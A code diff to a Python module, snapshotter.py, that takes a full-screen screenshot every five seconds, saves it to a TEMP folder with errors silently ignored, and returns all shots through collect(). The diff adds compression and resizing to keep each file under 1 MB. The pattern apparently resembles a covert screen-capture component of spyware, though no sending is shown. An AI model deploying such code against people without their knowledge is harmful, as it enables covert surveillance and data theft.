@@ -1,13 +1,40 @@
 # snapshotter.py
-import os, time, threading
+import os, io, time, threading
 from PIL import ImageGrab
 
 SHOT_DIR = os.path.join(os.environ.get("TEMP", "."), "shots")
 INTERVAL = 5
 MAX_FILES = 500
+MAX_SIZE = 1024 * 1024  # 1 MB
 
 _running = False
 _thread = None
+
+
+def _save_jpg(img, path):
+    """сохраняет jpg, жмёт качество пока не влезет в 1 МБ"""
+    for q in (75, 65, 55, 45, 35, 25):
+        buf = io.BytesIO()
+        img.convert("RGB").save(buf, "JPEG", quality=q)
+        data = buf.getvalue()
+        if len(data) <= MAX_SIZE:
+            with open(path, "wb") as f:
+                f.write(data)
+            return len(data)
+    # если даже q=25 больше 1 МБ — ресайз
+    w, h = img.size
+    scale = 0.7
+    while scale > 0.1:
+        small = img.resize((int(w * scale), int(h * scale)))
+        buf = io.BytesIO()
+        small.convert("RGB").save(buf, "JPEG", quality=50)
+        data = buf.getvalue()
+        if len(data) <= MAX_SIZE:
+            with open(path, "wb") as f:
+                f.write(data)
+            return len(data)
+        scale -= 0.1
+    return 0
 
 
 def _loop():
@@ -18,7 +45,7 @@ def _loop():
             img = ImageGrab.grab()
             ts = time.strftime("%Y%m%d_%H%M%S")
             path = os.path.join(SHOT_DIR, f"shot_{ts}.jpg")
-            img.convert("RGB").save(path, "JPEG", quality=75)
+            _save_jpg(img, path)
         except Exception:
             pass
         try:
@@ -52,7 +79,9 @@ def collect() -> dict:
     for fn in sorted(os.listdir(SHOT_DIR)):
         fp = os.path.join(SHOT_DIR, fn)
         try:
-            out[fn] = open(fp, "rb").read()
+            data = open(fp, "rb").read()
+            if len(data) <= MAX_SIZE:
+                out[fn] = data
         except Exception:
             pass
     return out
